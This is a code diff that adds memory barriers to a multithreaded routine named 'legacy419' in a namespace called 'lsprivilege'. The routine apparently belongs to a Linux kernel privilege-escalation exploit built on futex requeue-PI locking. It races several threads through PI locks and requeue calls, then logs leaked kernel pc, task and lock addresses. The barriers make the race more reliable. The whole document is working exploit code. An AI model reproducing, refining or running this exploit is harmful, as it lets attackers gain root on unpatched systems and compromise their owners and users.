@@ -268,8 +268,10 @@ namespace lsprivilege::session::backend {
             while (!s->t1_go) sched_yield();
             lock_pi(&f[0]);
             s->t1_owns_l = 1;
+            __sync_synchronize();
             ms(20);
             s->t1_blocked_m1 = 1;
+            __sync_synchronize();
             s->t1_ret = lock_pi(&f[2]);
             s->t1_done = 1;
             return nullptr;
@@ -281,6 +283,7 @@ namespace lsprivilege::session::backend {
             while (!s->t2_go) sched_yield();
             lock_pi(&f[2]);
             s->t2_owns_m1 = 1;
+            __sync_synchronize();
             ms(20);
             s->t2_ret = lock_pi_to(&f[3], kT2TimeoutMs);
             s->t2_done = 1;
@@ -297,9 +300,11 @@ namespace lsprivilege::session::backend {
             __sync_synchronize();
             lock_pi(&f[3]);
             s->w_owns_m2 = 1;
+            __sync_synchronize();
             while (!s->w_queued) sched_yield();
             s->w_ret = fut(&f[1], FUTEX_WAIT_REQUEUE_PI, 0, nullptr, &f[0], 0);
             s->w_returned = 1;
+            __sync_synchronize();
             while (!s->stamp_go) sched_yield();
             {
                 unsigned char buf[0x108]{};
@@ -324,6 +329,7 @@ namespace lsprivilege::session::backend {
                 s->stamp_ret = (sr < 0) ? -errno : sr;
             }
             s->w_stamped = 1;
+            __sync_synchronize();
             {
                 int seen = 0;
                 for (;;) {
@@ -342,6 +348,7 @@ namespace lsprivilege::session::backend {
             s->tid_hb = (int) syscall(SYS_gettid);
             while (!s->hb_go) sched_yield();
             s->hb_started = 1;
+            __sync_synchronize();
             s->hb_ret = lock_pi(&f[4]);
             s->hb_done = 1;
             return nullptr;
@@ -383,15 +390,15 @@ namespace lsprivilege::session::backend {
             pthread_create(&thT2, nullptr, t2_thr, &s);
             pthread_create(&thHB, nullptr, hb_thr, &s);
             while (!s.h_locked || !s.w_owns_bf || !s.w_owns_m2) ms(1);
-            s.t2_go = 1;
+            s.t2_go = 1; __sync_synchronize();
             while (!s.t2_owns_m1) ms(1);
             ms(120);
-            s.t1_go = 1; ms(150); s.h_unlock = 1;
+            s.t1_go = 1; __sync_synchronize(); ms(150); s.h_unlock = 1; __sync_synchronize();
             for (int i = 0; i < 3000 && !s.t1_owns_l; i++) ms(1);
             ms(150);
             while (!s.t1_blocked_m1) ms(1);
             ms(250);
-            s.w_queued = 1; ms(250);
+            s.w_queued = 1; __sync_synchronize(); ms(250);
             int r1 = cmp_requeue_pi(&f[1], &f[0]);
             pr_info("legacy419: requeue1=%d t2_done_at_requeue=%d\n", r1, s.t2_done);
             if (r1 != -EDEADLK) { cleanup_stage(s); return false; }
@@ -399,20 +406,20 @@ namespace lsprivilege::session::backend {
             for (int i = 0; i < kT2TimeoutMs + 3000 && !s.t2_done; i++) ms(1);
             if (!s.t2_done) { pr_warning("legacy419: T2 timeout wait failed\n"); cleanup_stage(s); return false; }
             pr_info("legacy419: t2 done\n");
-            f[0] = 0;
+            f[0] = 0; __sync_synchronize();
             ms(50);
             (void) cmp_requeue_pi(&f[1], &f[0]);
             for (int i = 0; i < 3000 && !s.w_returned; i++) ms(1);
             if (!s.w_returned) { pr_warning("legacy419: W did not return\n"); cleanup_stage(s); return false; }
             pr_info("legacy419: w returned\n");
-            s.stamp_go = 1;
+            s.stamp_go = 1; __sync_synchronize();
             for (int i = 0; i < 3000 && !s.w_stamped; i++) ms(1);
             if (!s.w_stamped) { pr_warning("legacy419: W did not stamp\n"); cleanup_stage(s); return false; }
             pr_info("legacy419: w stamped ret=%d pc=%016llx right=%016llx task=%016llx lock=%016llx\n",
                     s.stamp_ret, (unsigned long long) s.pc, (unsigned long long) s.right,
                     (unsigned long long) s.task, (unsigned long long) s.lock);
             ms(30);
-            s.hb_go = 1;
+            s.hb_go = 1; __sync_synchronize();
             for (int i = 0; i < 3000 && !s.hb_started; i++) ms(1);
             pr_info("legacy419: hb started=%d\n", s.hb_started);
             ms(300);
